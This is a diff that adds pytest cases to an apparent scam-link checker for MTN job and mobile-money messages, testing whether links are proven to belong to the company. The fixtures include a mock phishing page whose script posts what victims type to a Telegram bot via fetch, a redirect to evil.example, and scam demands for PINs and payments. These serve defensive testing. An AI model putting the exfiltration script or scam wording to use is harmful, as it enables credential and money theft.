@@ -12,6 +12,9 @@ MTN, OTHER = "c9b9cb50-3644-4db4-a267-fa84df2f4ceb", "11111111-2222-3333-4444-55
 AGES = {"forms.cloud.microsoft": 900, "docs.google.com": 9000, "bit.ly": 6000, "mtn.cm": 2700, "old-school.org": 4000}
 
 
+HOME = {"mtn.cm": ("https://docs.google.com/forms/d/e/REAL/viewform", "https://api.whatsapp.com/send/?phone=237650528787&type=phone_number", "https://partner.example/a")}
+
+
 def form(owner):
     ident = base64.urlsafe_b64encode(uuid.UUID(owner).bytes_le + bytes(range(40))).decode().rstrip("=")
     return f"https://forms.cloud.microsoft/Pages/ResponsePage.aspx?id={ident}&origin=QRCode"
@@ -31,7 +34,8 @@ def web(monkeypatch):
     monkeypatch.setattr(linkcheck, "age_days", lambda host, budget=5.0: AGES.get(host))
     monkeypatch.setattr(linkopen, "prefetch", lambda urls: None)
     monkeypatch.setattr(linkopen, "visit", lambda url, trace=None, budget=7.0: pages.get(url))
-    monkeypatch.setattr(linkopen, "organisation", lambda d: {"mtn.com": MTN}.get(d))
+    monkeypatch.setattr(linkopen, "organisation", lambda d: {"mtn.com": MTN, "mtn-group-jobs.com": MTN, "mtngroup.onmicrosoft.com": MTN, "other.onmicrosoft.com": OTHER}.get(d))
+    monkeypatch.setattr(linkopen, "_home", lambda d: {linkopen._same(a) for a in HOME.get(d, ())})
     return pages
 
 
@@ -55,6 +59,51 @@ def test_the_same_words_with_a_form_nobody_can_tie_to_the_company_stay_a_warning
 @pytest.mark.parametrize("extra", [" Pay 5000 FCFA to 677123456 before.", " Send your PIN to 677123456.", " Also register on https://mtn-jobs.xyz"])
 def test_a_genuine_form_does_not_excuse_what_else_the_message_asks(web, extra):
     assert check(JOB.format(form(MTN)) + extra)["verdict"] in ("suspicious", "scam")
+
+
+@pytest.mark.parametrize("link", ["https://mtngroup.sharepoint.com/sites/jobs/apply.aspx", "https://mtn-group-jobs.com/apply",
+                                  "https://docs.google.com/forms/d/e/REAL/viewform?usp=sf_link"])
+def test_other_proofs_that_a_link_is_theirs(web, link):
+    card = check(JOB.format(link))
+    assert card["verdict"] in ("looks_genuine", "cant_tell"), card["why"]
+
+
+@pytest.mark.parametrize("link", ["https://other.sharepoint.com/sites/jobs", "https://docs.google.com/forms/d/e/FAKE/viewform", "https://mtn-hiring.example/apply"])
+def test_without_a_proof_the_same_words_stay_a_warning(web, link):
+    assert check(JOB.format(link))["verdict"] in ("suspicious", "scam")
+
+
+def test_a_proven_link_does_not_excuse_a_demand(web):
+    assert check(JOB.format("https://mtn-group-jobs.com/apply") + " Pay 5000 FCFA to 677123456 before.")["verdict"] in ("suspicious", "scam")
+
+
+def test_a_site_they_only_link_to_is_never_proof(web):
+    out = agents._open_links(agents.Case("r", "", agents.intake(JOB.format("https://partner.example/b"), agents.Trace(echo=False))), agents.Trace(echo=False))
+    assert [(x.direction, x.weight) for x in out if x.tool == "link_owner"] == [("context", "weak")]
+
+
+def test_a_chat_their_site_publishes_is_known_by_its_number_only(web):
+    assert linkopen.vouched("https://wa.me/237650528787?text=Bonjour", ("mtn.cm",), True) == "mtn.cm"
+    assert linkopen.vouched("https://wa.me/237677000000", ("mtn.cm",), True) == ""
+
+
+def test_the_bare_name_of_a_shared_site_is_never_vouched_for(web):
+    assert linkopen.vouched("https://api.whatsapp.com", ("mtn.cm",), True) == ""
+    assert linkopen.vouched("https://docs.google.com/forms/d/e/OTHER", ("mtn.cm",), True) == ""
+
+
+def test_their_own_site_is_read_but_never_followed_elsewhere(monkeypatch):
+    pages = {"https://a.cm/": (200, {}, b"<a href='/careers'>x</a><a href='https://forms.gle/q?utm_source=w'>f</a>"),
+             "https://a.cm/careers": (302, {"location": "https://evil.example/"}, b"")}
+    monkeypatch.setattr(linkopen, "_get", lambda url, left, most=0: pages[url])  # evil.example would raise
+    assert linkopen._home_links("a.cm") == {"forms.gle/q"}
+
+
+def test_a_page_that_sends_what_you_type_to_a_chat(web, monkeypatch):
+    monkeypatch.setattr(linkopen, "_get", lambda url, left: (200, {}, b"<title>MTN MoMo</title><input name=phone><script>fetch('https://api.telegram.org/bot1:x/sendMessage')</script>"))
+    web["https://aide-compte.example/x"] = linkopen._visit("https://aide-compte.example/x")
+    card = check("Bonjour, voici la page https://aide-compte.example/x")
+    assert card["verdict"] in ("suspicious", "scam") and "Telegram" in str(card["why"])
 
 
 def test_a_short_link_is_judged_on_where_it_ends(web):
